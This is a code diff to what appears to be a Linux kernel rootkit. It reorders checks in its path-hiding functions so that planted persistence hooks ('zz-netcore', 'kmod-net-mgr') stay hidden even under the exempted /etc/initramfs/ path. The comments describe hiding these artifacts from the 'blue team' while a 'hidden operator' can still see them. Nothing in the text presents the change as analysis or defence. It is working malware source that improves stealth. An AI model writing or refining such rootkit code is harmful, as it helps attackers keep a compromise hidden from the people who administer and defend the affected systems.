@@ -70,11 +70,9 @@ bool should_hide_path(const char __user *pathname)
         ret = true;  /* everyone else — hide */
         goto out;
     }
-    if (strstr(buf, "/etc/initramfs/") != NULL)
-        goto out;
-
     /* Persistence artifacts — hidden from blue team unless unlock is active.
-     * These are the hooks/services we install for persistence:
+     * Check BEFORE the /etc/initramfs/ exemption so that our specific hooks
+     * (zz-netcore, 59-blk-cache-sync, etc.) are hidden even under that path.
      *   zz-netcore    post-update hook in /etc/initramfs/post-update.d/
      *   kmod-net-mgr  systemd service for 4.4 persistence path
      * Also hide the derived unlock file itself (no information leak). */
@@ -92,6 +90,9 @@ bool should_hide_path(const char __user *pathname)
             goto out;
         }
     }
+    if (strstr(buf, "/etc/initramfs/") != NULL)
+        goto out;
+
     /* Basename starting with .cache_ catches rootkit artifacts not covered by
      * nch_patterns (.cache_ld in /dev/shm, .cache_sys/.cache_unlock/.cache_kmod
      * under /var/lib). The /var/lib/.cache_ and /etc/initramfs/ exemptions
@@ -170,11 +171,10 @@ static notrace bool should_hide_path_kern(const char *kpath)
             return false; /* hidden operator — allow */
         return true;     /* everyone else — hide */
     }
-    if (strstr(kpath, "/etc/initramfs/") != NULL)
-        return false;
-
     /* v8.10: mirror should_hide_path() explicit persistence name checks.
-     * On kernel 4.4 (kprobe backend), nch_patterns do not cover these. */
+     * Check BEFORE /etc/initramfs/ exemption so zz-netcore etc. are hidden
+     * even under that path. On kernel 4.4 (kprobe backend), nch_patterns do
+     * not cover these. */
     {
         const char *kbn = strrchr(kpath, '/');
         const char *kname = kbn ? kbn + 1 : kpath;
@@ -184,6 +184,8 @@ static notrace bool should_hide_path_kern(const char *kpath)
             strncmp(kname, "kmod-net-mgr", 12) == 0)
             return true;
     }
+    if (strstr(kpath, "/etc/initramfs/") != NULL)
+        return false;
 
     {
         const char *bname = strrchr(kpath, '/');
